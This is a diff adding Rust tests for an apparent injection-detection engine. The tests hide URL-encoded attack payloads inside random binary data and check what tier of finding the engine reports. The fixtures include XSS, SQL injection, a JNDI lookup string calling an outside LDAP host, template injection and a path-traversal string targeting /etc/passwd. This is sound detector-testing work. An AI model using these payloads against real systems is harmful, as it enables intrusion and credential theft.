@@ -213,3 +213,71 @@ fn random_binary_value_is_cheap() {
         .join()
         .unwrap();
 }
+
+/// `payload` between two control bytes in the middle of 100 KiB of random
+/// bytes, with a PNG header or none.
+fn in_binary(payload: &str) -> [Vec<u8>; 2] {
+    [&b"\x89PNG\r\n\x1a\n\0\0\0\x0dIHDR"[..], b""].map(|header| {
+        let mut v = random_binary(header, 50 * 1024);
+        v.push(0x01);
+        v.extend_from_slice(payload.as_bytes());
+        v.push(0x01);
+        v.extend_from_slice(&random_binary(b"", 50 * 1024));
+        v
+    })
+}
+
+/// A decoded variant of a binary value is read only around its changes,
+/// a segment between control bytes at a time (#171): an encoded attack in
+/// a binary value is still found, High, on the decoded variant.
+#[test]
+fn encoded_attacks_in_binary_values_are_found_in_their_segments() {
+    let engine = Engine::new(Config::default().with_decode());
+    for (payload, lang) in [
+        ("<svg onload=alert%281%29>", Language::Xss),
+        ("%3Cscript%3Ealert(1)%3C/script%3E", Language::Xss),
+        ("1%27+UNION+SELECT+password+FROM+users--", Language::Sql),
+        ("x%27%20OR%201=1--", Language::Sql),
+        ("%24%7Bjndi:ldap://x.com/a%7D", Language::Lookup),
+        ("..%2F..%2F..%2Fetc%2Fpasswd", Language::Path),
+    ] {
+        for value in in_binary(payload) {
+            let rep = engine.inspect(&value);
+            let best = rep
+                .best
+                .unwrap_or_else(|| panic!("{payload}: {:?}", rep.incomplete));
+            assert_eq!(
+                (best.language, best.finding.tier),
+                (lang, Tier::High),
+                "{payload}"
+            );
+            assert!(!best.decode_path.is_empty(), "{payload}");
+            let raw = best.raw_span.expect("raw span");
+            assert!(
+                value[raw]
+                    .windows(4)
+                    .any(|w| payload.as_bytes().windows(4).any(|p| p == w)),
+                "{payload}: the raw span points at the payload"
+            );
+        }
+    }
+}
+
+/// A segment read alone starts where the value does not (a quote, a
+/// comment), so only its High findings count; a lower one is reported as
+/// a `segment_finding` notice, never a silent clean.
+#[test]
+fn segment_findings_below_high_are_notices() {
+    let engine = Engine::new(Config::default().with_decode());
+    for payload in ["%7B%7B7*7%7D%7D", "admin%27--"] {
+        for value in in_binary(payload) {
+            let rep = engine.inspect(&value);
+            assert!(rep.best.is_none(), "{payload}: {:?}", rep.best);
+            assert!(
+                rep.incomplete.iter().any(|i| i.reason == "segment_finding"),
+                "{payload}: {:?}",
+                rep.incomplete
+            );
+        }
+    }
+}
